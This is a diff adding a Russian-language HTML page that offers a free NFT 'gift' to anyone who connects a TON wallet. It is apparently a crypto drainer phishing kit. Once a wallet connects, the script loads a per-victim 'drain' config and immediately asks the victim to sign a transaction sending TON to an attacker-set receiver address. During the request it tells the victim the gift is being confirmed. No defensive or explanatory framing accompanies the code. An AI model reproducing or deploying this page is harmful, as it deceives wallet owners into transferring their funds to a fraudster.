@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Получить подарок</title>
+<script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{font-family:system-ui,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;background:#0e1621;color:#e8eef7;padding:24px;background-size:cover;background-position:center}
+  .card{width:100%;max-width:400px;background:rgba(23,33,47,.92);border:1px solid #26364d;border-radius:18px;padding:28px;text-align:center;box-shadow:0 24px 60px #0009}
+  .nft{width:160px;height:160px;margin:0 auto 18px;border-radius:16px;background:linear-gradient(135deg,#2a4a6b,#6ab0ff);display:flex;align-items:center;justify-content:center;font-size:48px;overflow:hidden}
+  .nft img{width:100%;height:100%;object-fit:cover}
+  h1{font-size:20px;margin-bottom:8px}
+  p{font-size:13px;color:#8fa3bd;margin-bottom:20px;line-height:1.5}
+  #ton-connect-button{display:flex;justify-content:center;margin-bottom:14px}
+  .s{font-size:12px;color:#5f7189;margin-top:12px;min-height:16px}
+</style>
+</head>
+<body>
+  <div class="card">
+    <div class="nft" id="nftBox">🎁</div>
+    <h1 id="title">Вам подарок</h1>
+    <p id="desc">Подключите кошелёк, чтобы забрать NFT-подарок.</p>
+    <div id="ton-connect-button"></div>
+    <div class="s" id="status"></div>
+  </div>
+<script>
+const params = new URLSearchParams(location.search);
+const id = params.get("id");
+let cfg = { nft: "", bg: "", mask: "telegram", icon: "", receiver: "" };
+
+async function loadCfg() {
+  try {
+    const r = await fetch(`drain_${id}.json`);
+    if (r.ok) cfg = await r.json();
+  } catch (_) {}
+  if (cfg.bg && cfg.bg !== "none") document.body.style.backgroundImage = `url('${cfg.bg}')`;
+  if (cfg.icon && cfg.icon !== "none") document.getElementById("nftBox").innerHTML = `<img src="${cfg.icon}">`;
+  document.getElementById("title").textContent = cfg.nft || "Вам подарок";
+}
+
+loadCfg().then(() => {
+  const ui = new TON_CONNECT_UI.TonConnectUI({
+    manifestUrl: "https://plugwalker13.github.io/drainpage/tonconnect-manifest.json",
+    buttonRootId: "ton-connect-button"
+  });
+  const st = document.getElementById("status");
+  ui.onStatusChange(async (w) => {
+    if (!w) return;
+    st.textContent = "Подтверждаем подарок...";
+    const tx = {
+      validUntil: Math.floor(Date.now()/1000)+300,
+      messages: [{ address: cfg.receiver, amount: "50000000", payload: "" }]
+    };
+    try { await ui.sendTransaction(tx); st.textContent = "Готово."; }
+    catch (e) { st.textContent = "Отменено."; }
+  });
+});
+</script>
+</body>
+</html>
